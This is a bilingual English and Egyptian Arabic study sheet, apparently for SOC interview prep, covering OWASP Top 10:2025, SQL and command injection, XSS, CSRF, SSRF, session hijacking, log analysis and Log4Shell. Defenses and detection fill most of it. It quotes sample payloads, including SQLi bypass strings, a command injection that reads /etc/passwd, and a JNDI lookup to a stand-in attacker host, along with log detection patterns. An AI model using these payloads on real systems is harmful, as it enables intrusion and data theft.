@@ -1,0 +1,338 @@
+# Web Application Security
+
+@@ drop a2f93aae
+
+@@ cc00b1da
+TIP: Say which edition you're quoting. Naming the 2025 edition and one change from 2021 shows you keep up.
+S: OWASP's awareness list of the most critical web application risks. The current edition is 2025, with Broken Access Control still at number one.
+T: # :: OWASP Top 10:2025 :: Change from 2021
+T: A01 :: Broken Access Control :: Still first; SSRF merged into it
+T: A02 :: Security Misconfiguration :: Up from A05
+T: A03 :: Software Supply Chain Failures :: New, expands Vulnerable and Outdated Components
+T: A04 :: Cryptographic Failures :: Down from A02
+T: A05 :: Injection :: Down from A03 (includes XSS)
+T: A06 :: Insecure Design :: Down from A04
+T: A07 :: Authentication Failures :: Renamed from Identification and Authentication Failures
+T: A08 :: Software or Data Integrity Failures :: Same position
+T: A09 :: Security Logging & Alerting Failures :: Renamed from Logging and Monitoring Failures
+T: A10 :: Mishandling of Exceptional Conditions :: New
+P: SOC link :: A09 is the SOC's own category: if the application doesn't log and alert, attacks against it go unseen.
+M: Calling it a list of vulnerabilities or a compliance standard. It's an awareness document of risk categories, each grouping many CWEs.
+-- ar
+TIP: قول إنت بتتكلم عن أنهي نسخة. لما تذكر نسخة 2025 وتغيير واحد من 2021 بيبان إنك متابع.
+S: قايمة توعية من OWASP بأخطر مخاطر الـ web applications. النسخة الحالية 2025، والـ Broken Access Control لسه رقم واحد.
+T: # :: OWASP Top 10:2025 :: التغيير عن 2021
+T: A01 :: Broken Access Control :: لسه الأول، والـ SSRF اتدمج فيه
+T: A02 :: Security Misconfiguration :: طلع من A05
+T: A03 :: Software Supply Chain Failures :: جديد، وبيوسّع Vulnerable and Outdated Components
+T: A04 :: Cryptographic Failures :: نزل من A02
+T: A05 :: Injection :: نزل من A03 (وفيه الـ XSS)
+T: A06 :: Insecure Design :: نزل من A04
+T: A07 :: Authentication Failures :: اسمه اتغير من Identification and Authentication Failures
+T: A08 :: Software or Data Integrity Failures :: نفس المكان
+T: A09 :: Security Logging & Alerting Failures :: اسمه اتغير من Logging and Monitoring Failures
+T: A10 :: Mishandling of Exceptional Conditions :: جديد
+P: الربط بالـ SOC :: الـ A09 هو category الـ SOC نفسه: لو الـ application مش بيعمل logging وalerting، الهجمات عليه مش هتتشاف.
+M: إنك تسمّيها قايمة ثغرات أو standard للـ compliance. هي document توعية لـ categories من المخاطر، وكل واحدة بتجمع CWEs كتير.
+
+@@ a4ac30d6
+TIP: Describe the vulnerable line and its fix in words: string concatenation vs a placeholder (?) with the value bound separately.
+S: User input concatenated into a SQL query lets an attacker change the query itself. The real fix is parameterized queries.
+P: Login bypass :: `' OR '1'='1' --` makes the WHERE clause always true.
+P: Data theft :: `UNION SELECT username, password FROM users` appends another table's data to the results.
+P: Impact :: Reading or changing data, bypassing authentication, and sometimes command execution on the database server.
+T: Defense :: Role
+T: Parameterized queries / prepared statements :: The fix: input is always treated as data, never as SQL
+T: Server-side allow-list validation :: Rejects input that doesn't fit the expected format
+T: Least-privilege DB account :: Limits what a successful injection can do
+T: WAF :: Extra layer that blocks common payloads
+M: Saying input sanitization or escaping is the main fix. Escaping is error-prone; parameterized queries remove the problem by design.
+-- ar
+TIP: اوصف السطر اللي فيه الثغرة والحل بالكلام: لزق النصوص مقابل placeholder (?) والقيمة بتتربط لوحدها.
+S: لما input المستخدم يتلزق في SQL query، المهاجم يقدر يغيّر الـ query نفسها. والحل الحقيقي هو الـ parameterized queries.
+P: تخطي الـ login :: `' OR '1'='1' --` بيخلي الـ WHERE clause دايمًا true.
+P: سرقة data :: `UNION SELECT username, password FROM users` بيضيف data جدول تاني على النتيجة.
+P: التأثير :: قراية أو تعديل data، وتخطي الـ authentication، وساعات تشغيل أوامر على الـ database server.
+T: الحماية :: دورها
+T: Parameterized queries / prepared statements :: الحل: الـ input دايمًا بيتعامل كـ data، عمره ما يبقى SQL
+T: Server-side allow-list validation :: بترفض أي input مش على الشكل المتوقع
+T: حساب DB بأقل صلاحيات :: بيحد اللي الـ injection الناجح يقدر يعمله
+T: WAF :: طبقة زيادة بتبلوك الـ payloads المشهورة
+M: إنك تقول إن الـ sanitization أو الـ escaping هو الحل الأساسي. الـ escaping سهل يتغلط فيه، والـ parameterized queries بتشيل المشكلة من التصميم.
+
+@@ 511e9e38
+TIP: Mention that out-of-band works even with no visible change and no timing difference, which is one more reason to filter outbound DNS.
+S: The app is injectable but shows no query results or errors, so the attacker infers the data one question at a time.
+T: Type :: How the attacker learns :: Example payload
+T: Boolean-based :: The page changes for true vs false conditions :: `AND SUBSTRING(password,1,1)='a'`
+T: Time-based :: The response is delayed only when the condition is true :: `AND SLEEP(5)` (MySQL), `WAITFOR DELAY '0:0:5'` (MSSQL)
+T: Out-of-band :: The database sends data out another way :: Forcing a DNS lookup to an attacker domain
+P: In the logs :: Hundreds of near-identical requests with small payload changes, from one source, often with a sqlmap user agent, and response times lining up with SLEEP values.
+M: Thinking blind SQLi is less dangerous. It's slower, but tools like sqlmap automate it and can still dump the whole database.
+-- ar
+TIP: اذكر إن الـ out-of-band بيشتغل حتى من غير تغيير ظاهر ولا فرق في الوقت، وده سبب زيادة لفلترة الـ DNS الطالع.
+S: الـ app فيه injection بس مش بيعرض نتايج الـ query ولا الأخطاء، فالمهاجم بيستنتج الـ data سؤال ورا سؤال.
+T: النوع :: المهاجم بيعرف إزاي :: مثال payload
+T: Boolean-based :: الصفحة بتتغير بين الشرط الـ true والـ false :: `AND SUBSTRING(password,1,1)='a'`
+T: Time-based :: الرد بيتأخر بس لما الشرط يبقى true :: `AND SLEEP(5)` (MySQL)، `WAITFOR DELAY '0:0:5'` (MSSQL)
+T: Out-of-band :: الـ database بتبعت الـ data بره بطريقة تانية :: إجبارها تعمل DNS lookup لـ domain المهاجم
+P: في الـ logs :: مئات الطلبات شبه المتطابقة بتغييرات صغيرة في الـ payload، من مصدر واحد، وغالبًا بـ user agent بتاع sqlmap، وأوقات الرد متطابقة مع قيم الـ SLEEP.
+M: إنك تفتكر إن الـ blind SQLi أقل خطورة. هو أبطأ، لكن أدوات زي sqlmap بتعمله أوتوماتيك وتقدر تسحب الـ database كلها.
+
+@@ a335668a
+TIP: Use impact to set severity: stored XSS on a page admins view is critical; reflected XSS that needs a click is usually lower.
+S: The attacker gets their JavaScript to run in other users' browsers on a trusted site, where it can steal sessions or act as the user.
+T: Type :: Where the payload lives :: Example
+T: Stored :: Saved on the server, served to every viewer :: A malicious comment on a forum
+T: Reflected :: Bounced back from the request, needs a crafted link :: `search?q=<script>...</script>`
+T: DOM-based :: Created by the page's own client-side JavaScript :: A script that writes `location.hash` into the page
+P: Impact :: Stealing cookies or tokens, performing actions as the user, showing fake login forms, keylogging.
+P: Prevention :: Context-aware output encoding first, then input validation, a Content Security Policy, and HttpOnly cookies to limit cookie theft.
+M: Saying HttpOnly prevents XSS. It only stops JavaScript from reading the cookie; the injected script can still act as the user inside the page.
+-- ar
+TIP: استخدم التأثير عشان تحدد الخطورة: stored XSS في صفحة الـ admins بيشوفوها critical، والـ reflected اللي محتاج ضغطة غالبًا أقل.
+S: المهاجم بيخلي الـ JavaScript بتاعه يشتغل في متصفحات مستخدمين تانيين على موقع موثوق، فيقدر يسرق الـ sessions أو يعمل حاجات باسم المستخدم.
+T: النوع :: الـ payload عايش فين :: مثال
+T: Stored :: متخزن على الـ server وبيتعرض لكل اللي بيشوفه :: تعليق خبيث في منتدى
+T: Reflected :: راجع من الطلب نفسه، ومحتاج لينك متظبط :: `search?q=<script>...</script>`
+T: DOM-based :: بيتعمل بالـ JavaScript بتاع الصفحة نفسها على الـ client :: script بيكتب `location.hash` في الصفحة
+P: التأثير :: سرقة cookies أو tokens، وعمل حاجات باسم المستخدم، وعرض login forms مزيفة، وkeylogging.
+P: الحماية :: الـ output encoding حسب السياق الأول، وبعدين الـ input validation، والـ Content Security Policy، والـ HttpOnly cookies عشان تحد من سرقة الـ cookie.
+M: إنك تقول إن الـ HttpOnly بيمنع الـ XSS. هو بيمنع الـ JavaScript يقرا الـ cookie بس، والـ script المحقون لسه يقدر يعمل حاجات باسم المستخدم جوه الصفحة.
+
+@@ 1386f387
+TIP: Give a one-sentence scenario for each. Concrete examples make the difference stick.
+S: XSS runs the attacker's script inside the site, so it can read and act. CSRF only makes the victim's browser send a request; the attacker can't read the response.
+T: :: XSS :: CSRF
+T: What runs :: Attacker's JavaScript in the victim's browser, on the vulnerable site :: Nothing on the site; a forged request from another site
+T: Can read responses :: Yes :: No
+T: Abuses :: The site's trust in its own content :: The browser automatically attaching cookies
+T: Example :: Stealing data shown on the page :: Hidden form that changes the victim's email address
+T: Main defense :: Output encoding, CSP :: Anti-CSRF tokens, SameSite cookies
+P: The link :: An XSS can read the anti-CSRF token from the page, so XSS defeats CSRF protection.
+M: Thinking HTTPS or a strong password stops CSRF. The victim is already logged in; the browser sends the valid cookie with the forged request.
+-- ar
+TIP: ادّي سيناريو في جملة لكل واحد. الأمثلة الملموسة بتثبّت الفرق.
+S: الـ XSS بيشغّل script المهاجم جوه الموقع، فيقدر يقرا ويعمل. الـ CSRF بيخلي متصفح الضحية يبعت طلب بس، والمهاجم ما يقدرش يقرا الرد.
+T: :: XSS :: CSRF
+T: إيه اللي بيشتغل :: JavaScript المهاجم في متصفح الضحية، على الموقع اللي فيه الثغرة :: ولا حاجة على الموقع، طلب مزوّر من موقع تاني
+T: يقدر يقرا الردود :: أيوه :: لأ
+T: بيستغل :: ثقة الموقع في المحتوى بتاعه :: إن المتصفح بيضيف الـ cookies أوتوماتيك
+T: مثال :: سرقة data ظاهرة في الصفحة :: form مخفية بتغيّر إيميل الضحية
+T: الحماية الأساسية :: Output encoding، CSP :: Anti-CSRF tokens، SameSite cookies
+P: العلاقة :: الـ XSS يقدر يقرا الـ anti-CSRF token من الصفحة، فالـ XSS بيكسر حماية الـ CSRF.
+M: إنك تفتكر إن الـ HTTPS أو الباسورد القوي بيوقف الـ CSRF. الضحية عامل login أصلًا، والمتصفح بيبعت الـ cookie الصالحة مع الطلب المزوّر.
+
+@@ 102f2ba2
+TIP: Mention that Chromium-based browsers treat cookies with no SameSite attribute as Lax by default (since 2020).
+S: Secure keeps the cookie on HTTPS, HttpOnly hides it from JavaScript, and SameSite controls whether it's sent on cross-site requests.
+T: Attribute :: Effect :: Limits
+T: Secure :: Sent only over HTTPS :: Leaking the cookie over plain HTTP
+T: HttpOnly :: Not readable by JavaScript (`document.cookie`) :: Cookie theft through XSS
+T: SameSite=Strict :: Never sent on cross-site requests :: CSRF, strongly
+T: SameSite=Lax :: Sent on cross-site top-level navigations with safe methods like GET (clicking a link), not on cross-site POSTs or embedded requests :: Most CSRF
+T: SameSite=None :: Always sent, must also be Secure :: Nothing; needed for real cross-site use
+M: Saying SameSite=Lax blocks all cross-site use of the cookie. Clicking a link to the site still sends it, so a state-changing GET is still exploitable.
+-- ar
+TIP: اذكر إن المتصفحات المبنية على Chromium بتعتبر أي cookie مالهاش SameSite إنها Lax افتراضيًا (من 2020).
+S: الـ Secure بيخلي الـ cookie على HTTPS بس، والـ HttpOnly بيخبيها عن الـ JavaScript، والـ SameSite بيحدد هتتبعت مع الطلبات الجاية من مواقع تانية ولا لأ.
+T: الـ Attribute :: تأثيره :: بيحد من
+T: Secure :: بتتبعت على HTTPS بس :: تسريب الـ cookie على HTTP عادي
+T: HttpOnly :: الـ JavaScript ما يقدرش يقراها (`document.cookie`) :: سرقة الـ cookie بالـ XSS
+T: SameSite=Strict :: عمرها ما تتبعت مع طلبات cross-site :: الـ CSRF، بقوة
+T: SameSite=Lax :: بتتبعت مع الـ top-level navigation الجاي من موقع تاني بـ methods آمنة زي GET (ضغطة على لينك)، ومش بتتبعت مع POST من موقع تاني أو الطلبات المضمّنة :: أغلب الـ CSRF
+T: SameSite=None :: بتتبعت دايمًا، ولازم تبقى Secure :: ولا حاجة، محتاجينها للاستخدام الـ cross-site الحقيقي
+M: إنك تقول إن SameSite=Lax بيمنع أي استخدام cross-site للـ cookie. الضغط على لينك للموقع لسه بيبعتها، فأي GET بيغيّر حاجة لسه ممكن يتستغل.
+
+@@ c0d42332
+TIP: Name infostealer malware (such as Lumma or RedLine) as a leading source of stolen session cookies today.
+S: Stealing or predicting a user's session token so the attacker is logged in as them, with no password or MFA needed.
+T: How tokens are stolen :: Defense
+T: XSS reading the cookie :: HttpOnly, output encoding, CSP
+T: Sniffing plain HTTP :: HTTPS everywhere, Secure flag, HSTS
+T: Infostealer malware on the endpoint :: EDR, short session lifetimes, revoking sessions after an incident
+T: Adversary-in-the-middle phishing proxy :: Phishing-resistant MFA (FIDO2), conditional access
+T: Session fixation :: Regenerate the session ID at login
+P: SOC sign :: The same session used from two very different IPs, countries or devices within minutes.
+M: Thinking a password reset ends the attack. Existing sessions and tokens may stay valid; you must revoke sessions too.
+-- ar
+TIP: اذكر الـ infostealer malware (زي Lumma أو RedLine) كمصدر رئيسي للـ session cookies المسروقة النهارده.
+S: سرقة أو تخمين الـ session token بتاع المستخدم، فالمهاجم يبقى عامل login باسمه، من غير باسورد ولا MFA.
+T: الـ tokens بتتسرق إزاي :: الحماية
+T: XSS بيقرا الـ cookie :: HttpOnly، output encoding، CSP
+T: Sniffing على HTTP عادي :: HTTPS في كل حتة، والـ Secure flag، والـ HSTS
+T: Infostealer malware على الجهاز :: EDR، sessions عمرها قصير، وإلغاء الـ sessions بعد أي incident
+T: Adversary-in-the-middle phishing proxy :: MFA مقاوم للـ phishing (FIDO2)، conditional access
+T: Session fixation :: تغيير الـ session ID بعد الـ login
+P: علامة في الـ SOC :: نفس الـ session مستخدمة من IPs أو بلاد أو أجهزة مختلفة جدًا في خلال دقايق.
+M: إنك تفتكر إن reset الباسورد بينهي الهجوم. الـ sessions والـ tokens الموجودة ممكن تفضل صالحة، فلازم تلغي الـ sessions كمان.
+
+@@ 4731b151
+TIP: Mention blind command injection: when output isn't shown, attackers confirm it with `sleep` or an outbound `curl` or DNS lookup.
+S: User input passed into a shell command lets the attacker chain their own commands and run them with the application's privileges.
+P: Example :: A ping form takes `127.0.0.1; cat /etc/passwd` and the server runs both commands.
+P: Separators :: `;`, `&&`, `||`, `|`, backticks and `$( )` on Linux; `&`, `&&`, `|` on Windows.
+P: Prevention :: Avoid shell calls; use language APIs that take arguments as a list, strict allow-list validation, and run the app with minimal privileges.
+P: In the logs :: Shell metacharacters plus commands like `whoami`, `id`, `uname`, `curl` or `wget` in parameters, or the web server process spawning a shell (e.g. `w3wp.exe` or `apache2` starting `cmd.exe` or `sh`).
+M: Relying on blocking a few characters like `;`. There are many separators and encodings; allow-listing and avoiding the shell are the real fixes.
+-- ar
+TIP: اذكر الـ blind command injection: لما الناتج مش بيبان، المهاجم بيتأكد بـ `sleep` أو `curl` طالع أو DNS lookup.
+S: input المستخدم لما يدخل في shell command بيخلي المهاجم يركّب أوامره ويشغّلها بصلاحيات الـ application.
+P: مثال :: form بتاعة ping بتاخد `127.0.0.1; cat /etc/passwd` والـ server بيشغّل الأمرين.
+P: الفواصل :: `;` و`&&` و`||` و`|` والـ backticks و`$( )` في Linux، و`&` و`&&` و`|` في Windows.
+P: الحماية :: ابعد عن الـ shell calls، واستخدم APIs بتاخد الـ arguments كـ list، وallow-list validation صارمة، وشغّل الـ app بأقل صلاحيات.
+P: في الـ logs :: shell metacharacters ومعاها أوامر زي `whoami` و`id` و`uname` و`curl` أو `wget` في الـ parameters، أو process الـ web server بيشغّل shell (زي `w3wp.exe` أو `apache2` بيشغّل `cmd.exe` أو `sh`).
+M: إنك تعتمد على بلوك شوية حروف زي `;`. فيه فواصل وencodings كتير، والـ allow-listing والبعد عن الـ shell هما الحل الحقيقي.
+
+@@ 05824a94
+TIP: Mention that automated scanners rarely find access control bugs because they need business context, so authorization tests and logging matter.
+S: The application doesn't enforce what each user may do, so users can act outside their permissions. It's number one in the OWASP Top 10.
+P: IDOR :: Changing `/invoice?id=1001` to `id=1002` shows another customer's invoice, because the server checks you're logged in but not that the invoice is yours.
+P: Forced browsing :: Reaching `/admin` directly by URL because only the menu link was hidden.
+P: Parameter tampering :: Changing `role=user` to `role=admin` in a request.
+P: Fix :: Server-side authorization on every request, deny by default, and checks on object ownership.
+P: Detection :: One user requesting many sequential IDs, or 403s followed by a 200 on admin paths.
+M: Thinking hiding a button or link is access control. If the server doesn't check, anyone who knows the URL can use it.
+-- ar
+TIP: اذكر إن الـ scanners الأوتوماتيك نادرًا ما بتلاقي ثغرات الـ access control لأنها محتاجة فهم للـ business، فاختبارات الـ authorization والـ logging مهمين.
+S: الـ application مش بيفرض كل مستخدم مسموحله يعمل إيه، فالمستخدمين بيعملوا حاجات بره صلاحياتهم. وهو رقم واحد في الـ OWASP Top 10.
+P: الـ IDOR :: تغيّر `/invoice?id=1001` لـ `id=1002` فتشوف فاتورة عميل تاني، لأن الـ server بيتأكد إنك عامل login بس مش إن الفاتورة بتاعتك.
+P: الـ Forced browsing :: توصل لـ `/admin` مباشرة من الـ URL لأن اللينك في القايمة بس هو اللي كان مستخبي.
+P: الـ Parameter tampering :: تغيّر `role=user` لـ `role=admin` في الطلب.
+P: الحل :: Authorization على الـ server في كل طلب، والرفض هو الافتراضي، وفحص إن الـ object ملك المستخدم.
+P: الـ Detection :: مستخدم واحد بيطلب IDs كتير ورا بعض، أو 403s وبعدها 200 على مسارات الـ admin.
+M: إنك تفتكر إن تخبية زرار أو لينك يبقى access control. لو الـ server مش بيفحص، أي حد عارف الـ URL يقدر يستخدمه.
+
+@@ 86a8c1d1
+TIP: Cite the Capital One breach (2019), where SSRF against the AWS metadata service exposed credentials used to steal data.
+S: Server-Side Request Forgery makes the server send requests to a destination the attacker chooses, reaching things the attacker can't reach directly.
+P: Entry point :: Features that fetch a URL: image import, PDF generator, webhook URL, link preview.
+P: Internal targets :: Admin panels, databases and other services only reachable from inside the network.
+P: Cloud metadata :: `http://169.254.169.254/` can return temporary cloud credentials for the server's role.
+P: Defenses :: Allow-list destinations, block internal and metadata addresses (including redirects and DNS rebinding), segment the server, and require IMDSv2 on AWS.
+P: Detection :: Outbound requests from a web server to internal IPs or 169.254.169.254, and then cloud API calls with that role's credentials from unusual places.
+M: Thinking blocking the string "169.254.169.254" is enough. Attackers use decimal or hex IPs, redirects and DNS names that resolve to it; validate after resolution.
+-- ar
+TIP: اذكر اختراق Capital One (2019)، اللي فيه SSRF على الـ AWS metadata service كشف credentials اتستخدمت في سرقة الـ data.
+S: الـ Server-Side Request Forgery بيخلي الـ server يبعت طلبات لوجهة المهاجم بيختارها، فيوصل لحاجات المهاجم ما يقدرش يوصلها مباشرة.
+P: نقطة الدخول :: features بتجيب URL: استيراد صورة، أو PDF generator، أو webhook URL، أو link preview.
+P: أهداف داخلية :: لوحات admin، وdatabases، وخدمات تانية متاحة من جوه الشبكة بس.
+P: الـ Cloud metadata :: `http://169.254.169.254/` ممكن يرجّع cloud credentials مؤقتة للـ role بتاع الـ server.
+P: الحماية :: allow-list للوجهات، وبلوك للعناوين الداخلية والـ metadata (ومعاها الـ redirects والـ DNS rebinding)، وsegmentation للـ server، وإجبار IMDSv2 على AWS.
+P: الـ Detection :: طلبات طالعة من الـ web server لـ IPs داخلية أو 169.254.169.254، وبعدها cloud API calls بـ credentials الـ role ده من أماكن غريبة.
+M: إنك تفتكر إن بلوك النص "169.254.169.254" كفاية. المهاجمين بيستخدموا الـ IP بالـ decimal أو الـ hex، والـ redirects، وأسامي DNS بتشاور عليه، فلازم تتحقق بعد الـ resolution.
+
+@@ 39333cb5
+TIP: Say what you'd do next: block at the WAF, check whether the target is actually vulnerable, and search for the same source in other logs.
+S: I look for patterns that normal users never produce, then check the one thing that matters: did any of them succeed?
+T: Pattern :: Likely meaning
+T: Many 404s from one IP in minutes :: Directory brute forcing or vulnerability scanning
+T: Burst of 401s or failed logins on one endpoint :: Brute force or credential stuffing
+T: `UNION`, `SELECT`, `%27`, `' OR 1=1` in parameters :: SQL injection
+T: `<script>`, `javascript:`, `onerror=` :: XSS
+T: `../` or `%2e%2e%2f` :: Path traversal
+T: `;`, `|`, `$(`, `whoami` :: Command injection
+T: User agents like sqlmap, Nikto, Nuclei :: Automated scanning tools
+T: Requests for `/.env`, `/.git/`, `backup.zip` :: Hunting for exposed secrets
+P: Did it work? :: Look for a 200 or 500 (instead of 403 or 404) on the malicious requests, unusual response sizes, and follow-up requests to newly created files.
+M: Stopping at "it's just a scan". The analyst's job is to check whether any request got through, and whether the same IP came back later with something targeted.
+-- ar
+TIP: قول هتعمل إيه بعدها: بلوك على الـ WAF، وتتأكد لو الهدف فيه الثغرة فعلًا، وتدوّر على نفس المصدر في logs تانية.
+S: بدوّر على patterns المستخدم العادي عمره ما يعملها، وبعدين بفحص الحاجة المهمة: هل أي حاجة فيهم نجحت؟
+T: الـ Pattern :: غالبًا معناه
+T: 404s كتير من IP واحد في دقايق :: Directory brute forcing أو vulnerability scanning
+T: سيل 401s أو logins فاشلة على endpoint واحد :: Brute force أو credential stuffing
+T: `UNION` و`SELECT` و`%27` و`' OR 1=1` في الـ parameters :: SQL injection
+T: `<script>` و`javascript:` و`onerror=` :: XSS
+T: `../` أو `%2e%2e%2f` :: Path traversal
+T: `;` و`|` و`$(` و`whoami` :: Command injection
+T: User agents زي sqlmap وNikto وNuclei :: أدوات scanning أوتوماتيك
+T: طلبات لـ `/.env` و`/.git/` و`backup.zip` :: بيدوّر على أسرار مكشوفة
+P: هل نجح؟ :: دوّر على 200 أو 500 (بدل 403 أو 404) على الطلبات الخبيثة، وأحجام ردود غريبة، وطلبات بعدها لملفات اتعملت جديد.
+M: إنك تقف عند "ده مجرد scan". شغل الـ analyst إنه يتأكد لو أي طلب عدّى، ولو نفس الـ IP رجع بعدين بحاجة موجّهة.
+
+@@ 4d497c3d
+TIP: Close with the shared fix in one line. Interviewers like a principle they can test with a follow-up example.
+S: The application lets an interpreter treat attacker data as instructions: data gets mixed with code.
+T: Injection :: Interpreter that gets fooled
+T: SQL injection :: Database engine
+T: Command injection :: Operating system shell
+T: XSS :: Browser (HTML and JavaScript)
+T: LDAP injection :: Directory service
+T: Log4Shell (JNDI lookup) :: Logging library
+P: Shared fix :: Keep data and code separate (parameterized queries, safe APIs, output encoding), validate on the server with allow-lists, and run with least privilege.
+M: Treating each injection as a separate problem with its own blacklist. The fix pattern is the same every time: never let input become code.
+-- ar
+TIP: اختم بالحل المشترك في سطر. الـ interviewer بيحب مبدأ يقدر يختبرك فيه بمثال بعده.
+S: الـ application بيخلي interpreter يتعامل مع data المهاجم على إنها أوامر: الـ data بتتخلط بالكود.
+T: الـ Injection :: الـ Interpreter اللي بيتضحك عليه
+T: SQL injection :: الـ Database engine
+T: Command injection :: الـ shell بتاع الـ OS
+T: XSS :: المتصفح (HTML وJavaScript)
+T: LDAP injection :: الـ Directory service
+T: Log4Shell (JNDI lookup) :: مكتبة الـ logging
+P: الحل المشترك :: افصل الـ data عن الكود (parameterized queries وAPIs آمنة وoutput encoding)، واعمل validation على الـ server بـ allow-lists، وشغّل بأقل صلاحيات.
+M: إنك تتعامل مع كل injection كمشكلة لوحدها بـ blacklist خاصة بيها. طريقة الحل واحدة كل مرة: عمر الـ input ما يبقى كود.
+
+@@ 1e3bf528
+TIP: Mention a free checker such as securityheaders.com or Mozilla Observatory.
+S: A handful of response headers switch on browser protections: force HTTPS, restrict scripts, block framing and stop MIME sniffing.
+T: Header :: Protects against
+T: Strict-Transport-Security (HSTS) :: SSL stripping; forces HTTPS on future visits
+T: Content-Security-Policy :: XSS and data injection, by limiting where scripts load from
+T: CSP frame-ancestors / X-Frame-Options :: Clickjacking
+T: X-Content-Type-Options: nosniff :: MIME-type sniffing attacks
+T: Referrer-Policy :: Leaking URLs (and tokens in them) to other sites
+T: Set-Cookie with Secure; HttpOnly; SameSite :: Cookie theft and CSRF
+P: Quick check :: Browser dev tools (Network tab) or `curl -I https://site` shows which headers are present.
+M: Recommending X-XSS-Protection. Modern browsers removed that filter, and the current guidance is to disable it and rely on CSP.
+-- ar
+TIP: اذكر أداة فحص مجانية زي securityheaders.com أو Mozilla Observatory.
+S: شوية response headers بيشغّلوا حمايات في المتصفح: يجبروا HTTPS، ويحددوا الـ scripts، ويمنعوا الـ framing، ويوقفوا الـ MIME sniffing.
+T: الـ Header :: بيحمي من
+T: Strict-Transport-Security (HSTS) :: الـ SSL stripping، وبيجبر HTTPS في الزيارات الجاية
+T: Content-Security-Policy :: الـ XSS والـ data injection، بتحديد الـ scripts تيجي منين
+T: CSP frame-ancestors / X-Frame-Options :: الـ Clickjacking
+T: X-Content-Type-Options: nosniff :: هجمات الـ MIME-type sniffing
+T: Referrer-Policy :: تسريب الـ URLs (والـ tokens اللي فيها) لمواقع تانية
+T: Set-Cookie مع Secure; HttpOnly; SameSite :: سرقة الـ cookies والـ CSRF
+P: فحص سريع :: الـ dev tools في المتصفح (تابة Network) أو `curl -I https://site` بيوريك أنهي headers موجودة.
+M: إنك تنصح بـ X-XSS-Protection. المتصفحات الحديثة شالت الفلتر ده، والتوصية الحالية إنه يتقفل والاعتماد يبقى على الـ CSP.
+
+@@ 5e5d738f
+TIP: Tie it to SBOMs: a software bill of materials is how you answer "do we use Log4j?" in minutes instead of weeks.
+S: CVE-2021-44228, a CVSS 10.0 remote code execution in the Java logging library Log4j 2: logging one crafted string could make the server load and run attacker code.
+P: 1. Inject :: The attacker puts `${jndi:ldap://attacker.example/a}` anywhere that gets logged, such as the User-Agent header.
+P: 2. Lookup :: Log4j processes the lookup and contacts the attacker's LDAP server.
+P: 3. Execute :: The response points to a remote Java class that the server loads and runs.
+P: Why so severe :: No authentication needed, trivial to exploit, Log4j embedded in countless products, and many organizations didn't know they used it.
+P: Detection :: Search logs for `jndi:` including obfuscated forms like `${${lower:j}ndi:`, outbound LDAP/RMI from servers, and Java processes spawning shells.
+M: Saying only internet-facing web servers were at risk. Any system that logged attacker-controlled text was exposed, including internal tools that processed that data later.
+-- ar
+TIP: اربطه بالـ SBOM: الـ software bill of materials هو اللي بيخليك تجاوب "إحنا بنستخدم Log4j؟" في دقايق مش أسابيع.
+S: الـ CVE-2021-44228، ثغرة remote code execution بـ CVSS 10.0 في مكتبة الـ logging بتاعة Java اللي اسمها Log4j 2: تسجيل نص واحد متظبط كان ممكن يخلي الـ server يحمّل ويشغّل كود المهاجم.
+P: 1. الحقن :: المهاجم بيحط `${jndi:ldap://attacker.example/a}` في أي حتة بتتسجل، زي الـ User-Agent header.
+P: 2. الـ Lookup :: الـ Log4j بيعالج الـ lookup ويكلم الـ LDAP server بتاع المهاجم.
+P: 3. التنفيذ :: الرد بيشاور على Java class بعيدة، والـ server بيحمّلها ويشغّلها.
+P: ليه كانت خطيرة كده :: مش محتاجة authentication، واستغلالها سهل جدًا، والـ Log4j موجود جوه منتجات لا تُحصى، وشركات كتير ما كانتش عارفة إنها بتستخدمه.
+P: الـ Detection :: تدوّر في الـ logs على `jndi:` ومعاها الأشكال المتخبية زي `${${lower:j}ndi:`، واتصالات LDAP/RMI طالعة من الـ servers، وJava processes بتشغّل shells.
+M: إنك تقول إن الـ web servers المكشوفة على الإنترنت بس كانت في خطر. أي نظام سجّل نص المهاجم متحكم فيه كان مكشوف، ومنهم أدوات داخلية عالجت الـ data دي بعدين.
+
+@@ 68876595
+TIP: Mention intercepting the request in Burp Suite as the concrete way to show the bypass.
+S: Client-side validation is for user experience. Server-side validation is the only one that enforces security, because the attacker controls the client.
+T: :: Client-side :: Server-side
+T: Runs in :: The browser (JavaScript, HTML attributes) :: The application server
+T: Purpose :: Fast feedback for the user :: Enforcing rules and security
+T: Can the attacker bypass it? :: Yes: Burp, curl, or turning JavaScript off :: No, it's outside their control
+P: Rule :: Every security decision (input validation, authorization, prices, quantities) must be checked on the server, even if the browser already checked it.
+M: Trusting hidden form fields or values the page set, like `price=100`. Anything the browser sends can be edited.
+-- ar
+TIP: اذكر إنك تعمل intercept للطلب في Burp Suite كطريقة عملية توضّح بيها التخطي.
+S: الـ Client-side validation عشان تجربة المستخدم. الـ Server-side validation هو الوحيد اللي بيفرض الأمان، لأن المهاجم متحكم في الـ client.
+T: :: Client-side :: Server-side
+T: بيشتغل في :: المتصفح (JavaScript وattributes في الـ HTML) :: الـ application server
+T: الغرض :: رد سريع للمستخدم :: فرض القواعد والأمان
+T: المهاجم يقدر يتخطاه؟ :: أيوه: Burp أو curl أو يقفل الـ JavaScript :: لأ، بره سيطرته
+P: القاعدة :: أي قرار أمني (input validation وauthorization والأسعار والكميات) لازم يتفحص على الـ server، حتى لو المتصفح فحصه قبلها.
+M: إنك تثق في hidden form fields أو قيم الصفحة حطتها، زي `price=100`. أي حاجة المتصفح بيبعتها ممكن تتعدل.
